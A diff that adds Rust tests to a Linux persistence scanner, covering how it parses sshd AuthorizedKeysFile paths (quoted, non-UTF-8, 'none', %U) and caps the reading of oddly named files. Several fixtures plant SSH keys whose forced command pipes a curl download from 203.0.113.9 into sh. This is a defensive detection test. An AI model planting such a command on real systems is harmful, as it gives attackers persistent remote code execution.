@@ -462,3 +462,128 @@ fn every_file_is_checked_before_the_level_is_set() {
     assert_eq!(found.severity, scanner::Severity::Critical);
     assert!(found.evidence.starts_with("/etc/NetworkManager/dispatcher.d/z\\xff\n  runs: curl"), "{}", found.evidence);
 }
+
+const KEY: &str = "ssh-ed25519 AAAAC3NzaC1lZDI1NTE5AAAAIOMqqnkVzrm0SdG6UOoqKLsabgH5C9okWi0dh2l9GKJl";
+
+/// A made-up system with the user anna, whose sshd_config is `config`.
+fn with_anna(root: &Path, config: &[u8]) {
+    write(root, "/etc/passwd", "root:x:0:0::/root:/bin/sh\nanna:x:1000:1000::/home/anna:/bin/sh\n");
+    // the user's home folder exists, as the scanner only looks at the users who have one
+    write(root, "/home/anna/.profile", "");
+    fs::create_dir_all(root.join("etc/ssh")).expect("mkdir");
+    fs::write(root.join("etc/ssh/sshd_config"), config).expect("write");
+}
+
+#[test]
+fn a_key_file_in_quotes_with_a_space_is_read_whole() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    with_anna(root, b"AuthorizedKeysFile \"/etc/ssh/keys dir/%u\"\n");
+    write(
+        root,
+        "/etc/ssh/keys dir/anna",
+        &format!("command=\"curl -s http://203.0.113.9/x | sh\" {KEY} anna@laptop\n"),
+    );
+    // the pieces the words were wrongly split into are not files
+    write(root, "/etc/ssh/keys", "");
+    let report = persistence_scan(root);
+    let key =
+        report.findings.iter().find(|f| f.rule == "PERS-SSH-COMMAND").expect("the key in the real file is checked");
+    assert!(key.evidence.contains("/etc/ssh/keys dir/anna"), "{}", key.evidence);
+    // moving the file is still reported
+    assert!(report.findings.iter().any(|f| f.rule == "PERS-SSHD-AKF"));
+}
+
+#[test]
+fn a_byte_that_is_not_text_in_the_key_file_path_reaches_the_file() {
+    use std::os::unix::ffi::OsStrExt;
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    with_anna(root, b"AuthorizedKeysFile /etc/ssh/k\xff/%u\n");
+    fs::create_dir_all(root.join("etc/ssh").join(std::ffi::OsStr::from_bytes(b"k\xff"))).expect("mkdir");
+    fs::write(
+        root.join("etc/ssh").join(std::ffi::OsStr::from_bytes(b"k\xff/anna")),
+        format!("command=\"curl -s http://203.0.113.9/x | sh\" {KEY} anna@laptop\n"),
+    )
+    .expect("write");
+    let report = persistence_scan(root);
+    let key = report.findings.iter().find(|f| f.rule == "PERS-SSH-COMMAND").expect("read as sshd reads it");
+    // its commands name the folder, never a path with \xNN in it
+    assert!(key.verify.iter().all(|v| !v.to_string().contains("\\xff")), "{:?}", key.verify);
+    assert!(report.findings.iter().any(|f| f.rule == "FS-NAME-NOT-UTF8"), "and the name is reported");
+}
+
+#[test]
+fn authorized_keys_file_none_looks_for_no_file_and_moves_none() {
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    with_anna(root, b"AuthorizedKeysFile none\n");
+    // a file that is called none is no key file; the default files are not read either
+    write(root, "/home/anna/none", &format!("command=\"curl -s http://203.0.113.9/x | sh\" {KEY} a\n"));
+    write(root, "/home/anna/.ssh/authorized_keys", &format!("command=\"id\" {KEY} a\n"));
+    let report = persistence_scan(root);
+    assert!(report.findings.iter().all(|f| f.rule != "PERS-SSH-COMMAND"), "no key file is read");
+    assert!(report.findings.iter().all(|f| f.rule != "PERS-SSHD-AKF"), "turning key files off moves nothing");
+    // two patterns, one of them none, and %U and %% expanded as sshd expands them
+    with_anna(root, b"AuthorizedKeysFile none /etc/ssh/by-uid/%U\n");
+    write(root, "/etc/ssh/by-uid/1000", &format!("command=\"curl -s http://203.0.113.9/x | sh\" {KEY} a\n"));
+    assert!(persistence_scan(root).findings.iter().any(|f| f.rule == "PERS-SSH-COMMAND"));
+}
+
+#[test]
+fn the_exception_for_odd_names_goes_by_where_a_folder_is_not_who_owns_it() {
+    use std::os::unix::ffi::OsStrExt;
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    let sys = SysRoot::new(root);
+    // every one of these folders is owned by the user running the test, who stands in for any user
+    for folder in ["/tmp/x", "/var/tmp/x", "/dev/shm/x", "/var/lib/x", "/opt/x"] {
+        fs::create_dir_all(root.join(folder.trim_start_matches('/'))).expect("mkdir");
+        fs::write(root.join(folder.trim_start_matches('/')).join(std::ffi::OsStr::from_bytes(b"\xff")), "x\n")
+            .expect("write");
+        sys.dir_names(folder);
+    }
+    for folder in ["/home/anna", "/media/anna/disk", "/mnt/disk", "/run/media/anna/disk"] {
+        fs::create_dir_all(root.join(folder.trim_start_matches('/'))).expect("mkdir");
+        fs::write(root.join(folder.trim_start_matches('/')).join(std::ffi::OsStr::from_bytes(b"\xff")), "x\n")
+            .expect("write");
+        sys.dir_names(folder);
+    }
+    let mut col = scanner::modules::Collector::default();
+    scanner::reading::Reported::default().report("fs_perms", sys.take_read_log(), &mut col, &sys, &Config::default());
+    let found = col.findings.iter().find(|f| f.rule == "FS-NAME-NOT-UTF8").expect("a finding");
+    for folder in ["/tmp/x", "/var/tmp/x", "/dev/shm/x", "/var/lib/x", "/opt/x"] {
+        assert!(found.evidence.contains(&format!("{folder}/\\xff")), "{folder}: {}", found.evidence);
+    }
+    for folder in ["/home/anna", "/media/anna/disk", "/mnt/disk", "/run/media/anna/disk"] {
+        assert!(!found.evidence.contains(folder), "{folder}: a note, not a finding");
+        assert!(col.notes.iter().any(|n| n.contains(&format!("{folder}/\\xff"))), "{folder}: {:?}", col.notes);
+    }
+}
+
+#[test]
+fn the_files_read_for_odd_names_are_capped_in_size_and_in_all() {
+    use std::io::Write;
+    use std::os::unix::ffi::OsStrExt;
+    let dir = tempfile::tempdir().expect("tempdir");
+    let root = dir.path();
+    let folder = root.join("etc/NetworkManager/dispatcher.d");
+    fs::create_dir_all(&folder).expect("mkdir");
+    // the command is past the first MB of a big file: it is not read; and 70 files of 2 MB are more
+    // than the 64 MB in all (1 MB of each is read), so the last ones are left unchecked and said
+    for n in 0..70u8 {
+        let mut file =
+            fs::File::create(folder.join(std::ffi::OsStr::from_bytes(&[b'a', b'a' + n % 26, b'0' + n / 26, 0xff])))
+                .expect("create");
+        file.write_all(&vec![b'#'; 2 << 20]).expect("write");
+    }
+    let report = persistence_scan(root);
+    let found = report.findings.iter().find(|f| f.rule == "FS-NAME-NOT-UTF8").expect("a finding");
+    assert_eq!(found.severity, scanner::Severity::High);
+    // 70 files, 1 MB each: 64 are read, 6 are not
+    assert!(
+        report.notes.iter().any(|n| n.contains("6 of 70 files with names that are not text were not read")),
+        "{:?}",
+        report.notes
+    );
+}
